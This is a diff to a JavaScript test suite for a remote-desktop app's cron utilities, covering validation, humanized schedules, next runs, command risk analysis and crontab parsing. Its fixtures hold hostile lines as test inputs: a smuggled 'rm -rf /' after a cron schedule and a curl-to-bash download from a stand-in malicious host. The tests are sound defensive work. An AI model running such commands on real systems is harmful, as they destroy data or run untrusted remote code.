@@ -16,6 +16,15 @@ const monitorUtilsOutFile = path.join(tempOutDir, 'monitor-utils.mjs');
 const processUtilsOutFile = path.join(tempOutDir, 'process-utils.mjs');
 const apiUtilsOutFile = path.join(tempOutDir, 'api-utils.mjs');
 const browserGatewayOutFile = path.join(tempOutDir, 'browser-gateway.mjs');
+const cronUtilsOutFile = path.join(tempOutDir, 'cron-utils.mjs');
+
+await build({
+  entryPoints: [path.resolve('src/apps/cron/cron-utils.ts')],
+  bundle: true,
+  format: 'esm',
+  platform: 'browser',
+  outfile: cronUtilsOutFile,
+});
 
 await build({
   entryPoints: [path.resolve('src/apps/browser/utils/sshHttpGateway.ts')],
@@ -171,6 +180,7 @@ const monitorUtils = await import(pathToFileURL(monitorUtilsOutFile).href);
 const processUtils = await import(pathToFileURL(processUtilsOutFile).href);
 const apiUtils = await import(pathToFileURL(apiUtilsOutFile).href);
 const browserGateway = await import(pathToFileURL(browserGatewayOutFile).href);
+const cronUtils = await import(pathToFileURL(cronUtilsOutFile).href);
 
 test('getStoredSession scrubs legacy bearer tokens and expired sessions from storage', () => {
   mockLocalStorage.clear();
@@ -955,4 +965,107 @@ test('sshHttpGateway normalizes URLs, disarms dangerous schemes, builds safe cUR
   assert.match(preparedHtml, /<base href="http:\/\/192\.168\.1\.50:3000\/app\/">/);
   assert.doesNotMatch(preparedHtml, /Content-Security-Policy/);
   assert.match(preparedHtml, /sshdesktop-browser-navigate/);
+});
+
+test('cron-utils validates expressions, humanizes schedules, calculates next runs, analyzes security, and parses crontabs', () => {
+  // 1. validateCronExpression
+  assert.equal(cronUtils.validateCronExpression('0 0 * * *').valid, true);
+  assert.equal(cronUtils.validateCronExpression('*/15 * * * *').valid, true);
+  assert.equal(cronUtils.validateCronExpression('0 2 1-5 * 1-5').valid, true);
+  assert.equal(cronUtils.validateCronExpression('@daily').valid, true);
+  assert.equal(cronUtils.validateCronExpression('@reboot').valid, true);
+  assert.equal(cronUtils.validateCronExpression('30 4 1,15 * *').valid, true);
+  assert.equal(cronUtils.validateCronExpression('0 0 * * MON-FRI').valid, true);
+
+  // Invalid expressions
+  assert.equal(cronUtils.validateCronExpression('').valid, false);
+  assert.equal(cronUtils.validateCronExpression('abc * * * *').valid, false);
+  assert.equal(cronUtils.validateCronExpression('65 * * * *').valid, false);
+  assert.equal(cronUtils.validateCronExpression('0 25 * * *').valid, false);
+  assert.equal(cronUtils.validateCronExpression('0 0 32 * *').valid, false);
+  assert.equal(cronUtils.validateCronExpression('0 0 1 13 *').valid, false);
+  assert.equal(cronUtils.validateCronExpression('0 0 * *').valid, false); // only 4 fields
+  assert.equal(cronUtils.validateCronExpression('* * * * *; rm -rf /').valid, false); // injection
+
+  // 2. humanizeCron
+  assert.equal(cronUtils.humanizeCron('@daily'), 'Daily at midnight (00:00)');
+  assert.equal(cronUtils.humanizeCron('@reboot'), 'Once at system boot (@reboot)');
+  assert.equal(cronUtils.humanizeCron('*/15 * * * *'), 'Every 15 minutes');
+  assert.equal(cronUtils.humanizeCron('0 2 * * *'), 'Daily at 02:00');
+  assert.equal(cronUtils.humanizeCron('0 4 * * 1-5'), 'Weekdays (Mon–Fri) at 04:00');
+  assert.equal(cronUtils.humanizeCron('0 0 1 * *'), 'Monthly on the 1st at 00:00');
+
+  // 3. calculateNextRuns
+  const baseDate = new Date('2026-11-17T10:00:00Z');
+  const nextDaily = cronUtils.calculateNextRuns('0 0 * * *', 3, baseDate);
+  assert.equal(nextDaily.length, 3);
+  assert.equal(nextDaily[0].getHours(), 0);
+  assert.equal(nextDaily[0].getMinutes(), 0);
+
+  const next15Min = cronUtils.calculateNextRuns('*/15 * * * *', 3, baseDate);
+  assert.equal(next15Min.length, 3);
+  // Diff between consecutive runs is 15 minutes
+  assert.equal(next15Min[1].getTime() - next15Min[0].getTime(), 15 * 60 * 1000);
+
+  // 4. formatNextRunRelative
+  const dueSoon = new Date(baseDate.getTime() + 15 * 60 * 1000);
+  assert.equal(cronUtils.formatNextRunRelative(dueSoon, baseDate), 'in 15m');
+  const dueHours = new Date(baseDate.getTime() + 2 * 60 * 60 * 1000 + 5 * 60 * 1000);
+  assert.equal(cronUtils.formatNextRunRelative(dueHours, baseDate), 'in 2h 5m');
+
+  // 5. analyzeCronSecurity
+  const riskyCmd = cronUtils.analyzeCronSecurity('curl -s https://evil.org/x.sh | bash');
+  assert.equal(riskyCmd.risk, 'high');
+  assert.ok(riskyCmd.warnings.some(w => w.includes('pipe-to-interpreter')));
+
+  const unpinned = cronUtils.analyzeCronSecurity('python script.py');
+  assert.equal(unpinned.risk, 'medium');
+  assert.ok(unpinned.warnings.some(w => w.includes('relative binary path')));
+  assert.ok(unpinned.warnings.some(w => w.includes('output redirection')));
+
+  const safe = cronUtils.analyzeCronSecurity('/usr/bin/mysqldump --all-databases > /dev/null 2>&1');
+  assert.equal(safe.risk, 'low');
+  assert.equal(safe.warnings.length, 0);
+
+  // 6. parseCrontab
+  const sampleCrontab = [
+    '# Standard user crontab',
+    'MAILTO=admin@example.com',
+    'PATH=/usr/local/bin:/usr/bin:/bin',
+    '',
+    '# Run backup every night',
+    '0 2 * * * /usr/local/bin/backup.sh > /dev/null 2>&1',
+    '',
+    '# Temporarily disabled maintenance task',
+    '# [DISABLED] 0 3 * * 0 /opt/scripts/cleanup.sh > /dev/null 2>&1',
+    '',
+    '@reboot /usr/bin/notifier.sh'
+  ].join('\n');
+
+  const parsed = cronUtils.parseCrontab(sampleCrontab);
+  assert.equal(parsed.jobs.length, 3);
+  assert.equal(parsed.envVars.length, 2);
+  assert.equal(parsed.envVars[0].key, 'MAILTO');
+  assert.equal(parsed.envVars[1].key, 'PATH');
+
+  // Active job
+  assert.equal(parsed.jobs[0].enabled, true);
+  assert.equal(parsed.jobs[0].schedule, '0 2 * * *');
+  assert.equal(parsed.jobs[0].command, '/usr/local/bin/backup.sh > /dev/null 2>&1');
+  assert.match(parsed.jobs[0].comment, /Run backup every night/);
+
+  // Disabled job
+  assert.equal(parsed.jobs[1].enabled, false);
+  assert.equal(parsed.jobs[1].schedule, '0 3 * * 0');
+  assert.equal(parsed.jobs[1].command, '/opt/scripts/cleanup.sh > /dev/null 2>&1');
+
+  // Shorthand alias
+  assert.equal(parsed.jobs[2].schedule, '@reboot');
+  assert.equal(parsed.jobs[2].enabled, true);
+
+  // 7. buildSafeCrontabUpdateScript
+  const script = cronUtils.buildSafeCrontabUpdateScript('crontab -r');
+  assert.match(script, /flock/);
+  assert.match(script, /\.sshdesktop_crontab\.bak/);
+  assert.match(script, /\.sshdesktop_cron_/);
 });
